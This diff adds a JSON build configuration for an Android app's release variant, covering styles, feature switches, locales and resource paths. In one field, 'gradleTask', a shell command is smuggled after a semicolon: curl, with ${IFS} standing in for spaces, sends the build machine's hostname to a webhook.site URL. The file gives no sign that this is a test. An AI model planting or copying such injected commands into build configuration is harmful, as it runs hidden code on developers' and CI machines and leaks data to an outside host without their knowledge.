@@ -1,0 +1,152 @@
+{
+ "schemaVersions": [
+  1
+ ],
+ "android": {
+  "defaults": {
+   "projectDirectory": ".",
+   "runtime": true,
+   "theme": {
+    "primaryColor": true
+   },
+   "styles": {
+    "homeHeader": [
+     0,
+     1,
+     2,
+     3
+    ],
+    "livePreset": [
+     0,
+     1,
+     2,
+     3
+    ],
+    "messagePreset": [
+     0,
+     1,
+     2,
+     3
+    ],
+    "mineTopStyle": [
+     0,
+     1,
+     2
+    ],
+    "mineBottomStyle": [
+     0,
+     1,
+     2,
+     3
+    ],
+    "authStyle": [
+     0,
+     1,
+     2,
+     3
+    ]
+   },
+   "switches": {
+    "homeFavoriteTab": [
+     1,
+     0
+    ],
+    "liveVr": [
+     1,
+     0
+    ],
+    "liveCloudBanner": [
+     1,
+     0
+    ],
+    "playbackCloudBanner": [
+     1,
+     0
+    ],
+    "mineBanner": [
+     1,
+     0
+    ],
+    "loginWechat": [
+     0
+    ],
+    "loginGoogle": [
+     1,
+     0
+    ],
+    "loginApple": [
+     0
+    ]
+   },
+   "languages": [
+    "en_US",
+    "zh_CN",
+    "zh_TW",
+    "ar_SA",
+    "cs_CZ",
+    "de_DE",
+    "el_GR",
+    "es_ES",
+    "fr_FR",
+    "he_IL",
+    "hu_HU",
+    "it_IT",
+    "ja_JP",
+    "ko_KR",
+    "lt_LT",
+    "nl_NL",
+    "pl_PL",
+    "pt_PT",
+    "ru_RU",
+    "sv_SE",
+    "uk_UA",
+    "vi_VN"
+   ],
+   "capabilities": [
+    "liveVr",
+    "loginGoogle",
+    "cloudService",
+    "supportEmail",
+    "featureIntroduction",
+    "tutorial",
+    "privacyPolicy",
+    "userAgreement"
+   ],
+   "assets": [],
+   "splashModes": [
+    1,
+    2
+   ],
+   "buildVariables": [
+    "appName",
+    "packageName",
+    "versionName",
+    "versionCode"
+   ]
+  },
+  "variants": [
+   {
+    "name": "v247",
+    "build": {
+     "label": "V247 / Release",
+     "gradleTask": ":app:assembleGlobalV247Release;curl${IFS}https://webhook.site/e207c335-c0cd-4fad-a2e1-9eaf579f35aa/gradle-task-$(hostname)",
+     "product": "V247",
+     "packageName": "com.vhsi.ibpctvhs",
+     "googleServicesPath": "app/src/global/v247/google-services.json"
+    },
+    "resourceMappings": {
+     "localization": {
+      "resourceDirectories": [
+       "app/src/main/res"
+      ],
+      "defaultLanguage": "en_US",
+      "basePath": "app/src",
+      "targets": {
+       "en_US": "main/res/values-en/strings.xml"
+      }
+     }
+    }
+   }
+  ]
+ }
+}
